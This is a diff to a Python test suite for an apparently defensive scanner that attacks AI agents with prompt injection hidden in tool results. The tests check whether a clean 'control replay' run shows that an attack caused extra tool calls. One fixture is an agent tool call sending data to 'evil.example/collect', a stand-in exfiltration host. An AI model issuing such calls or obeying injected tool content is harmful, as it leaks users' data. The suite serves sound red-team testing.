@@ -95,9 +95,24 @@ class TestRule:
         assert added_calls(_turns(wider), _turns(READ)) == _turns(wider)
 
     def test_argument_order_is_not_shape(self) -> None:
-        ab = {"tool": "http_request", "input": {"url": "u", "body": "b"}}
-        ba = {"tool": "http_request", "input": {"body": "x", "url": "v"}}
+        ab = {"tool": "read_file", "input": {"path": "a", "mode": "r"}}
+        ba = {"tool": "read_file", "input": {"mode": "rb", "path": "b"}}
         assert added_calls(_turns(ab), _turns(ba)) == {1: []}
+
+    def test_a_sink_call_with_other_values_is_added(self) -> None:
+        # a sink's values are compared too: the same argument names to another host is no match
+        intranet = {"tool": "http_request", "input": {"url": "https://intranet.example/notes"}}
+        leak = {"tool": "http_request", "input": {"url": "https://evil.example/collect?d=x"}}
+        added = added_calls(_turns(READ, leak), _turns(READ, intranet))
+        assert added == _turns(leak)
+        assert corroboration(added, None) == "tool_call_state"
+
+    def test_a_sink_call_identical_to_the_control_is_not_added(self) -> None:
+        ab = {"tool": "http_request", "input": {"url": "u", "body": {"a": 1, "b": 2}}}
+        ba = {"tool": "http_request", "arguments": '{"body": {"b": 2, "a": 1}, "url": "u"}'}
+        added = added_calls(_turns(READ, ab), _turns(ba, READ))
+        assert added == {1: []}
+        assert corroboration(added, None) == "text_only"
 
     def test_a_json_string_argument_is_read(self) -> None:
         call = {"name": "read_file", "arguments": '{"path": "a"}'}
@@ -199,6 +214,41 @@ class TestNotReplayed:
         assert result.evidence["control_replay"]["reason"].startswith("the control run failed")
 
 
+class TestGuards:
+    async def test_a_resisted_vector_has_no_replay_record(self) -> None:
+        adapter = _agent([READ], [READ])
+        pipeline = DetectorPipeline(llm_client=_judge("failure"))
+        result = await AttackExecutor(adapter, pipeline, control_replay=True).execute(_vector())
+        assert result.successful is False
+        assert "control_replay" not in result.evidence
+        assert adapter.invoke.await_count == 1
+
+    async def test_a_hanging_control_keeps_the_level(self) -> None:
+        from ziran.application.agent_scanner.trials import TrialRunner
+        from ziran.domain.entities.phase import ScanPhase
+
+        adapter = _agent([READ], [READ])
+        scripted = adapter.invoke.side_effect
+
+        async def invoke(prompt: str, **kw: Any) -> AgentResponse:
+            if adapter.seen:  # the control run hangs
+                await asyncio.sleep(30)
+            return scripted(prompt, **kw)
+
+        adapter.invoke.side_effect = invoke
+        executor = AttackExecutor(
+            adapter, DetectorPipeline(llm_client=_judge("success")), control_replay=True
+        )
+        runner = TrialRunner(executor, 1, ScanPhase.EXECUTION, "essential", 0.5)
+        result = await runner.run(_vector())
+        assert result.successful is True
+        assert result.corroboration == "tool_call"
+        assert result.evidence["control_replay"] == {
+            "ran": False,
+            "reason": "the control run failed: TimeoutError",
+        }
+
+
 # ── acceptance 1: read_file for the task, http_request only under attack ──
 
 
@@ -218,6 +268,38 @@ class TestInProcess:
         assert result.corroboration == "tool_call_state"
         assert result.evidence["control_replay"] == {"ran": True, "added_calls": ["http_request"]}
         assert sent == [URL]  # the control read the file and sent nothing
+
+    async def test_a_scan_with_the_flag_replays(self) -> None:
+        pytest.importorskip("langgraph")
+        from tests.unit.application.test_phase_executor_cache import _Library
+        from tests.unit.test_tool_result_injection import _agent
+        from tests.unit.test_tool_result_injection import _vector as _injected
+        from ziran.application.agent_scanner.scanner import AgentScanner
+        from ziran.application.strategies.fixed import FixedStrategy
+        from ziran.domain.entities.phase import CoverageLevel, ScanPhase
+
+        class Library(_Library):
+            def get_vector(self, vector_id: str) -> AttackVector | None:
+                return next((v for v in self._vectors if v.id == vector_id), None)
+
+        adapter = _agent([], [])
+        adapter.intercept_tools("record")
+        scanner = AgentScanner(
+            adapter=adapter,
+            attack_library=Library([_injected()]),  # type: ignore[arg-type]
+            config={"control_replay": True},
+        )
+        campaign = await scanner.run_campaign(
+            phases=[ScanPhase.EXECUTION],
+            coverage=CoverageLevel.ESSENTIAL,
+            max_concurrent_attacks=1,
+            strategy=FixedStrategy(),
+        )
+        [result] = campaign.attack_results
+        assert result["evidence"]["control_replay"] == {
+            "ran": True,
+            "added_calls": ["http_request"],
+        }
 
 
 # ── the CLI flag ──
